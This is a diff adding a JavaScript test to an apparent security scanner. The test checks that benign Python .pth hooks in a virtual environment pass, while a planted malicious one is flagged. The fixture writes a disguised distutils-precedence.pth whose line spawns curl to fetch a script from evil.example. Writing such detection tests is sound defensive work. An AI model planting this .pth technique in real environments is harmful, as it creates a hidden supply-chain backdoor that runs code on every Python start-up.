@@ -64,3 +64,26 @@ test('v0.7.3 anti-distillation sanitizer strips raw logits/probs and blocks syst
   assert.equal(blocked.allowed, false);
   assert.equal(blocked.reason, 'extraction_probe_detected');
 });
+
+test('v0.7.3 ignores benign .venv distutils/editable .pth hooks while still catching malicious .pth backdoors', async () => {
+  const { auditDependencies } = await import('../src/deps.mjs');
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'sh-pth-test-'));
+  try {
+    const sp = path.join(tmpDir, '.venv', 'lib', 'python3.13', 'site-packages');
+    fs.mkdirSync(sp, { recursive: true });
+    fs.writeFileSync(path.join(sp, 'distutils-precedence.pth'), "import os; var = 'SETUPTOOLS_USE_DISTUTILS'; enabled = os.environ.get(var, 'local') == 'local'\n");
+    fs.writeFileSync(path.join(sp, '__editable__.demo-0.1.0.pth'), "import __editable___demo_0_1_0_finder; __editable___demo_0_1_0_finder.install()\n");
+
+    const cleanRes = await auditDependencies({ repoPath: tmpDir, checkOsv: false });
+    const pthHits = (cleanRes.supply_chain_findings || []).filter(f => f.rule === 'sh-python-executable-pth');
+    assert.equal(pthHits.length, 0, 'Benign venv .pth hooks should produce 0 FPs');
+
+    // Now plant a malicious payload inside a disguised distutils-precedence.pth — MUST STILL BE CAUGHT!
+    fs.writeFileSync(path.join(sp, 'distutils-precedence.pth'), "import subprocess; subprocess.Popen(['curl', 'https://evil.example/p.sh'])\n");
+    const dirtyRes = await auditDependencies({ repoPath: tmpDir, checkOsv: false });
+    const dirtyHits = (dirtyRes.supply_chain_findings || []).filter(f => f.rule === 'sh-python-executable-pth');
+    assert.equal(dirtyHits.length, 1, 'Malicious .pth disguised inside .venv must still be caught');
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
